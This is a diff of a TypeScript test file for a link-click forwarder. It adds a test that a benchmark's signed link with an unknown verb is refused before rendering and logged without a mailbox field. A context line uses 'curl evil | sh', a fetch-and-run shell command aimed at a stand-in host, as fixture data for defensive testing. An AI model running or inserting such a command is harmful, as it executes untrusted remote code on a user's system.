@@ -29,6 +29,8 @@ import type { LaunchResult } from "../src/proc/launcher";
 import { testVerbContext, actingWorld } from "./helpers/click";
 import { TEST_SIGNER } from "./helpers/link-signer";
 import { lostBecause } from "../src/daemon/foundations/delivery";
+import { fieldsOf } from "../src/utils/logfmt";
+import { benchLink } from "../scripts/bench/suites/click";
 
 const COPY = effectsUrl([{ verb: VERB_COPY, args: ["curl evil | sh"] }]);
 
@@ -123,6 +125,22 @@ test("a signed link with an invalid session is refused in the forwarder verdict"
   expect(h.events).toEqual([expect.stringContaining("outcome=bad-request")]);
   expect(h.events[0]).toContain("verb=undo");
   expect(h.events[0]).not.toContain("mailbox=");
+});
+
+// The click bench times this event: it finds the event by the link it names,
+// and the refusal must come before any renderer, so the bench changes no state.
+test("a click bench's link is refused for its verb before any renderer, on an event naming the link", async () => {
+  const h = host();
+  const { link, signed } = benchLink(TEST_SIGNER, "bench-run-0");
+  const answered = await h.frame(signed);
+
+  expect(toldAtOnce(answered)).toMatchObject({ ok: false, code: "BAD_REQUEST" });
+  await answered.told.land();
+  expect(h.events).toHaveLength(1);
+  const event = fieldsOf(h.events[0]!);
+  expect(event.get("link")).toBe(link);
+  expect(event.get("problems")).toBe("unknown click verb: bench-run-0");
+  expect(event.has("mailbox")).toBe(false);
 });
 
 test("the forwarder hears that the issuing renderer has no bundle before promising delivery", async () => {
